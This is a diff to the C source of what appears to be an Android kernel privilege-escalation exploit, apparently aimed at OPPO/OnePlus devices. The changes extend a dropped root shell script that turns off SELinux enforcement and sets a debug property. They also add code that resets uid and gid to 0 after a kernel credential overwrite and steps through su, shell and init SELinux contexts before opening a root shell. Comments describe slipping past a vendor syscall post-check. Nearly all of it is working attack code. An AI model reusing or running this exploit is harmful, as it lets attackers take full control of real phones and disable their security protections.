@@ -923,8 +923,11 @@ static void write_root_script(void) {
   const char *script =
     "#!/system/bin/sh\n"
     "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
+    "echo '[*] ctx='$(cat /proc/self/attr/current 2>/dev/null)\n"
+    "grep -E '^(Uid|Gid|CapEff):' /proc/self/status 2>/dev/null\n"
     "id\n"
-    "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
+    "echo 0 > /sys/fs/selinux/enforce; echo '[*] syswrite='$?\n"
+    "setprop debug.ghostlock 1 2>/dev/null; echo '[*] setprop='$?\n"
     "echo '[*] enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
     "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
   write(sfd, script, strlen(script));
@@ -1056,6 +1059,27 @@ static void child_main(struct child_pipes *p) {
   }
 
   close(p->cmd_r); close(p->uid_w);
+
+  /* W2 pointed cred at init_cred, whose gid/suid neighbour got clobbered by
+   * the rb_erase side write.  Commit a private cred copy with clean ids;
+   * entry uid is already 0, so oplus_invoke_syscall skips its post check. */
+  syscall(SYS_setresgid, 0, 0, 0);
+  syscall(SYS_setresuid, 0, 0, 0);
+
+  /* init_cred carries the kernel SID.  System services (property_service,
+   * init ctl) are not reachable from that domain, so try a userspace root
+   * domain before exec'ing the shell.  SELinux is permissive here. */
+  {
+    static const char *ctxs[] = { "u:r:su:s0", "u:r:shell:s0", "u:r:init:s0" };
+    for (size_t i = 0; i < sizeof(ctxs) / sizeof(ctxs[0]); i++) {
+      int cf = open("/proc/self/attr/current", O_WRONLY);
+      if (cf < 0) break;
+      ssize_t w = write(cf, ctxs[i], strlen(ctxs[i]));
+      close(cf);
+      if (w == (ssize_t)strlen(ctxs[i])) break;
+    }
+  }
+
   pid_t gc = fork();
   if (gc == 0) {
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
